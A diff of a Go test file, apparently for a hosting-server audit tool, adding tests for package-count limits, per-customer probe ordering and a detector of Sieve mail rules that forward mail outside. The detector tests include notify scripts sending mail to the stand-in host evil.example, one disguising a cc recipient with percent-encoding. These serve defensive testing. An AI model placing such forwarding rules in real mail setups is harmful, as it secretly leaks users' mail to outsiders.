@@ -31,15 +31,52 @@ func TestASiteWithTooManyApplicationsHidesNoOther(t *testing.T) {
 }
 
 func TestThePackagesOfOneSiteAreBounded(t *testing.T) {
-	b := packageBudget{used: map[string]int{}}
-	big := deps.Result{Status: deps.StatusOK, Ecosystem: "npm", Packages: make([]deps.Package, 4000)}
-	var got []string
-	for range 3 {
-		got = append(got, b.keep("a", big).Status)
+	list := func(n int) deps.Result {
+		return deps.Result{Status: deps.StatusOK, Ecosystem: "npm", Packages: make([]deps.Package, n)}
 	}
-	got = append(got, b.keep("b", big).Status)
+	b := packageBudget{used: map[string]int{}}
+	var got []any
+	for _, site := range []string{"a", "a", "a", "b"} {
+		app := map[string]any{}
+		b.put(app, site, list(4000))
+		got = append(got, app["deps"].(map[string]any)["status"])
+	}
 	if fmt.Sprint(got) != "[ok ok too_large ok]" {
 		t.Fatalf("%v", got)
+	}
+	// A customer with many folders, first in the order, leaves room for the others.
+	b, apps := packageBudget{used: map[string]int{}}, []map[string]any{}
+	for i := range 9 {
+		app := map[string]any{}
+		b.put(app, fmt.Sprint(i), list(map[bool]int{true: maxSitePackages, false: 500}[i < 7]))
+		apps = append(apps, app)
+	}
+	for i, app := range apps[7:] {
+		if app["deps"].(map[string]any)["status"] != deps.StatusOK {
+			t.Errorf("site %d lost its packages", i+7)
+		}
+	}
+	if b.all > maxAllPackages {
+		t.Errorf("%d packages", b.all)
+	}
+}
+
+func TestEveryCustomerIsLookedAtBeforeTheSecondDomainOfOne(t *testing.T) {
+	hosted := map[string]hostedSite{"d.test": {root: "var/www/vhosts/d.test/httpdocs"}}
+	domains := []string{}
+	for _, d := range []string{"a1.test", "a2.test", "a3.test"} {
+		hosted[d] = hostedSite{root: "var/www/vhosts/a.test/" + d}
+		domains = append(domains, d)
+	}
+	if got := fmt.Sprint(inTurn(append(domains, "d.test", "unknown.test"), hosted)); got != "[0 3 4 1 2]" {
+		t.Fatal(got)
+	}
+	p := newAppProbes(context.Background())
+	defer p.end()
+	p.share(1)
+	p.spent["a.test"] = p.customer
+	if p.exposed(collect.Deps{}, hosted["a2.test"], "a2.test", nil); !p.cut {
+		t.Error("another domain of the same customer has its own time")
 	}
 }
 
@@ -138,12 +175,16 @@ func TestAVeryLargeQueueIsStillReported(t *testing.T) {
 
 func TestSieveNotifySendsTheMailOutside(t *testing.T) {
 	for script, want := range map[string]string{
-		`notify :message "${text}" "mailto:x@evil.example";`:           "[evil.example] true",
-		`notify "MAILTO:a%40evil.example,b@c.example?to=d@e.example";`: "[evil.example c.example e.example] true",
-		`notify "xmpp:x@evil.example";`:                                "[] true",
-		`notify :method "mailto" :options "x@evil.example";`:           "[] false",
-		`require ["enotify"]; keep;`:                                   "[] true",
-		`notify "mailto:${who}";`:                                      "[] false",
+		`notify :message "${text}" "mailto:x@evil.example";`:                      "[evil.example] true",
+		`notify "MAILTO:a%40evil.example,b@c.example?to=d@e.example";`:            "[evil.example c.example e.example] true",
+		`notify "xmpp:x@evil.example";`:                                           "[] true",
+		`notify :method "mailto" :options "x@evil.example";`:                      "[] false",
+		`notify "mailto:me@local.example?%63c=x@evil.example";`:                   "[local.example evil.example] true",
+		`notify "mailto:me@local.example?%zz=x@evil.example";`:                    "[] false",
+		`notify :method "mailto" :options "x@evil.example" :message "New: mail";`: "[] false",
+		`notify :importance "1" :options ["a","b"] "mailto:x@evil.example";`:      "[evil.example] true",
+		`require ["enotify"]; keep;`:                                              "[] true",
+		`notify "mailto:${who}";`:                                                 "[] false",
 	} {
 		if d, ok := sieveRedirects(script); fmt.Sprint(d, " ", ok) != want && fmt.Sprintf("%v %v", d, ok) != want {
 			t.Errorf("%s: %v %v, want %s", script, d, ok, want)
